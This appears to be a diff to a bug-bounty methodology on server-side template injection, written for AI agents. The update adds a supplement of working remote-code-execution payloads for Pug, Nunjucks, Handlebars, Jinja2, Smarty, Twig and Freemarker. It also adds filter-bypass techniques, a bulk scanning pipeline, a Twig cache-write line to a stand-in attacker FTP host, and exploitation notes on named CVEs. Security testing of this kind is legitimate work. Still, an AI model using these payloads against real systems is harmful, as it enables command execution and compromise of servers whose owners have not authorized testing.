@@ -2,10 +2,10 @@
 class: ssti
 kind: bug-bounty-methodology
 audience: ai-agent
-version: 1.0
-last-refresh: "2026-12-02"
-source: "authored to vault conventions; facts verified against upstream sources 2026-12-02"
-provenance: "upstream facts: PortSwigger Web Security Academy (Server-side template injection; Exploiting SSTI — detect/identify/exploit model, polyglot, plaintext vs code context, decision tree, Mako/ERB/Velocity exploit forms; accessed 2026-12-02), OWASP WSTG 'Testing for Server-side Template Injection' (accessed 2026-12-02), Jinja/Flask documentation (autoescape is an XSS control; SandboxedEnvironment is the SSTI control; accessed 2026-12-02), PayloadsAllTheThings SSTI (engine fingerprints and native-code directives, cross-checked; accessed 2026-12-02), SSTImap project (maintained Tplmap successor; accessed 2026-12-02); corpus: 20 writeup files (marker-gated; internal coverage ledger); rewritten, not imported"
+version: 1.1
+last-refresh: "2026-12-15"
+source: "authored to vault conventions; facts verified against upstream sources 2026-12-02; supplement 1 2026-12-15: engine-coverage gaps (Node/Django/Handlebars), gadget and filter-bypass additions, advisory-verified product homes — rewritten from aw-junaid/bug-bounty methodology (MIT; accessed 2026-12-15; facts verified against primary advisories), additions-only"
+provenance: "upstream facts: PortSwigger Web Security Academy (Server-side template injection; Exploiting SSTI — detect/identify/exploit model, polyglot, plaintext vs code context, decision tree, Mako/ERB/Velocity exploit forms; accessed 2026-12-02), OWASP WSTG 'Testing for Server-side Template Injection' (accessed 2026-12-02), Jinja/Flask documentation (autoescape is an XSS control; SandboxedEnvironment is the SSTI control; accessed 2026-12-02), PayloadsAllTheThings SSTI (engine fingerprints and native-code directives, cross-checked; accessed 2026-12-02), SSTImap project (maintained Tplmap successor; accessed 2026-12-02); corpus: 20 writeup files (marker-gated; internal coverage ledger); rewritten, not imported; supplement 1 2026-12-15: aw-junaid/bug-bounty SSTI.md and Server-Side Template Injection.md cheatsheet (MIT; accessed 2026-12-15) — product CVEs verified against primary advisories (Tandoor GHSA-r6rj-h75w-vj8v / CVE-2025-23211, Bagisto GHSA-5j4h-4f72-qpm6 / CVE-2026-21448 and GHSA-mqhg-v22x-pqj8 / CVE-2026-21449, Relate GHSA-v7x4-8gw7-v3q9 / CVE-2024-32406); additions-only"
 ---
 
 # Server-Side Template Injection (SSTI) Methodology
@@ -473,3 +473,98 @@ CVEs; and never echo raw template-engine errors to the caller.
   documentation) — accessed 2026-12-02.
 - SSTImap project repository (maintained Tplmap successor; capability
   set) — accessed 2026-12-02.
+
+## Supplement (2026-12-15) — engine-coverage gaps, filter bypasses, advisory-verified product homes
+
+Source: aw-junaid/bug-bounty SSTI methodology and cheatsheet,
+rewritten, additions-only. Most of both files duplicates the phases
+above — the detection polyglot, arithmetic probes, engine
+differentials, blind decision table, and the first directives 3.1
+already lists for Jinja2, Twig, Smarty, Freemarker, Velocity, ERB,
+Mako, Tornado, and Thymeleaf. Nine deltas survived the diff; every
+product CVE below was verified against its primary advisory.
+
+1. **Node-family engines absent from 3.1.** Pug/Jade compiles embedded
+   code directly: `#{process.mainModule.require('child_process').execSync('id')}`.
+   EJS templates are JavaScript, and `<%- ... %>`
+   emits unescaped expression output, so the whole object graph is
+   reachable. Nunjucks reaches it through
+   `{{ global.process.mainModule.require('child_process').execSync('id') }}`.
+   Django's engine carries a built-in `{% debug %}` tag that dumps the
+   render context — a one-token disclosure probe when attacker text
+   reaches template source.
+
+2. **Handlebars is not safely "logic-less".** 2.2 prices pure
+   Handlebars as data-access-capped; the default Node library has
+   documented constructor-walk gadgets reachable from an attacker
+   template (the `{{#with (lookup this.constructor.constructor
+   'return process.mainModule...')()}}` family). Treat a Handlebars
+   crossing as RCE-capable until version and configuration say
+   otherwise — do not close the finding on the engine family alone.
+
+3. **Jinja2: select the class by name, not by index.** 3.1 warns that
+   subclass indices vary across Python versions; the answer is a loop
+   that finds the class at render time:
+
+       {% for c in [].__class__.__base__.__subclasses__() %}
+         {% if c.__name__ == 'Popen' %}
+           {{ c('id', shell=True, stdout=-1).communicate() }}
+         {% endif %}
+       {% endfor %}
+
+   Flask's context functions are additional object-graph roots:
+   `url_for.__globals__` and `get_flashed_messages.__globals__` reach
+   `__builtins__` and `__import__('os')` the same way `lipsum` and
+   `cycler` do.
+
+4. **Smarty additions.** `{$smarty.version}` is a one-token engine and
+   version fingerprint. Where `{php}` blocks are gone, `{if
+   system('id')}{/if}` still evaluates inside the tag; the
+   `Smarty_Internal_Write_File::writeFile(...)` form writes a file
+   through the engine when function calls are otherwise unreachable.
+
+5. **Twig additions.** The legacy 1.x chain in 3.1 needs its second
+   step: `{{_self.env.registerUndefinedFilterCallback('exec')}}`
+   followed by `{{_self.env.getFilter('id')}}` fires the callback. The
+   cache-write route is `_self.env.setCache('ftp://ATTACKER/')` then
+   `_self.env.loadTemplate('...')`, landing template content on an
+   attacker-controlled store.
+
+6. **Freemarker without the Execute class.**
+   `<#assign ex="freemarker.template.utility.ObjectConstructor"?new()>`
+   then `${ex("java.lang.ProcessBuilder","id").start()}` constructs and
+   starts the builder directly — the documented alternative when the
+   `Execute` utility is unavailable.
+
+7. **Split the expression across fields.** Where the application
+   concatenates several caller-controlled fields into one template
+   source and validates each field independently, the per-field filter
+   loses: open an expression and a string literal in field one
+   (`{{ 7*7 ~ "`), close it in field two (`" }}`). The literal absorbs
+   the glue markup the application inserts between the fields, and the
+   concatenated source parses. The same two-parser seam as 3.2's
+   keyword-splitting, one level up.
+
+8. **Bulk probe pipeline.** Mine archived URLs, substitute a unique
+   arithmetic marker for every parameter value (qsreplace-class
+   substitution such as `ssti{{9*9}}`), replay the batch, and grep
+   responses for the evaluated form (`ssti81`) — a crossing found
+   without opening a single page. Probe headers alongside parameters:
+   `X-Forwarded-For` and `User-Agent` reach template passes in log,
+   notify, and render features.
+
+9. **Advisory-verified product homes (grep these before testing
+   generically, per 0.3).** Tandoor Recipes CVE-2025-23211 (GHSA-
+   r6rj-h75w-vj8v) — Jinja2 SSTI in recipe instructions, any
+   authenticated user, fixed 1.5.24; the markdown pass neutralises
+   `_`, `*`, backticks, and link syntax, so stock payloads die and
+   `|attr()`-chain forms with escaped dunders survive — a live lesson
+   that a crossing behind a rendering pass needs filter-adapted
+   payloads — and Docker Compose deployments render as root. Bagisto
+   CVE-2026-21448 (GHSA-5j4h-4f72-qpm6, fixed 2.3.10) — checkout
+   address fields carry `{{7*7}}` that renders as `49` in the admin
+   order view: low-privilege write, admin render, the second-order
+   shape of intake question 4. Bagisto CVE-2026-21449 (GHSA-mqhg-
+   v22x-pqj8) — the same shape in profile first/last name. Relate
+   CVE-2024-32406 (GHSA-v7x4-8gw7-v3q9, fixed 2024.1) — a
+   user-controlled exam-ticket format compiled as Jinja2.
